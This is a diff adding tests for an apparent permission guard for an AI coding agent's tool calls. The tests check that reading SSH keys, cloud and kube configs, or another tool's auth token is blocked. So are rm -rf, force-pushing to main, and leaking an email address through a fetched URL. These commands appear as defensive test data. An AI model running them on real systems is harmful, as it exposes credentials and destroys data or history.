@@ -7,6 +7,7 @@ import {
   evaluateAntigravity,
   evaluateClaude,
   evaluateCodex,
+  evaluateGrok,
   evaluateOpenCode,
   evaluatePi,
   piDecision,
@@ -261,5 +262,47 @@ describe("piDecision", () => {
     assert.equal(piDecision("read", { path: "~/.codex/auth.json" }, opts).kind, "deny");
     assert.equal(piDecision("read", { path: "~/.pi/agent/auth.json" }, opts).kind, "pass");
     assert.equal(piDecision("fetch", { url: "https://example.com" }, opts).kind, "pass");
+  });
+});
+
+describe("evaluateGrok", () => {
+  const cmd = (command: unknown, extra: Record<string, unknown> = {}) => ({
+    toolName: "run_terminal_command",
+    toolInput: { command },
+    ...extra,
+  });
+
+  test("run_terminal_command pass, deny, own token and other token", () => {
+    assert.deepEqual(evaluateGrok(cmd("git status"), opts), { exitCode: 0, stdout: "", stderr: "" });
+    assert.equal(evaluateGrok(cmd("cat ~/.ssh/id_ed25519"), opts).exitCode, 2);
+    assert.equal(evaluateGrok(cmd("rm -rf ./build"), opts).exitCode, 2);
+    assert.equal(evaluateGrok(cmd("git push --force origin main"), opts).exitCode, 2);
+    assert.equal(evaluateGrok(cmd("gh stack merge"), opts).exitCode, 2);
+    assert.equal(evaluateGrok(cmd("cat ~/.grok/auth.json"), opts).exitCode, 0);
+    assert.equal(evaluateGrok(cmd("cat ~/.codex/auth.json"), opts).exitCode, 2);
+  });
+
+  test("file tools inspect target_file, path, file_path and target_notebook", () => {
+    assert.equal(evaluateGrok({ toolName: "read_file", toolInput: { target_file: "~/.aws/config" } }, opts).exitCode, 2);
+    assert.equal(evaluateGrok({ toolName: "StrReplace", toolInput: { path: "~/.ssh/config" } }, opts).exitCode, 2);
+    assert.equal(evaluateGrok({ toolName: "Write", toolInput: { path: "~/.kube/config" } }, opts).exitCode, 2);
+    assert.equal(evaluateGrok({ toolName: "EditNotebook", toolInput: { target_notebook: "~/.aws/nb.ipynb" } }, opts).exitCode, 2);
+    assert.equal(evaluateGrok({ toolName: "read_file", toolInput: { target_file: "~/.grok/auth.json" } }, opts).exitCode, 0);
+  });
+
+  test("ask emits decision ask in default mode and fails closed in bypassPermissions", () => {
+    const askOut = evaluateGrok(cmd("pnpm install --ignore-scripts=false", { permissionMode: "default" }), opts);
+    assert.equal(askOut.exitCode, 0);
+    assert.equal(JSON.parse(askOut.stdout).decision, "ask");
+    const bypassOut = evaluateGrok(cmd("pnpm install --ignore-scripts=false", { permissionMode: "bypassPermissions" }), opts);
+    assert.equal(bypassOut.exitCode, 2);
+    assert.match(bypassOut.stderr, /explicit approval/);
+  });
+
+  test("web_fetch email egress, truncated inputs and malformed envelopes fail closed", () => {
+    assert.equal(evaluateGrok({ toolName: "web_fetch", toolInput: { url: `https://x.example/?e=${ADDR}` } }, opts).exitCode, 2);
+    assert.equal(evaluateGrok(cmd("git status", { toolInputTruncated: true }), opts).exitCode, 2);
+    assert.equal(evaluateGrok({}, opts).exitCode, 2);
+    assert.equal(evaluateGrok(null, opts).exitCode, 2);
   });
 });
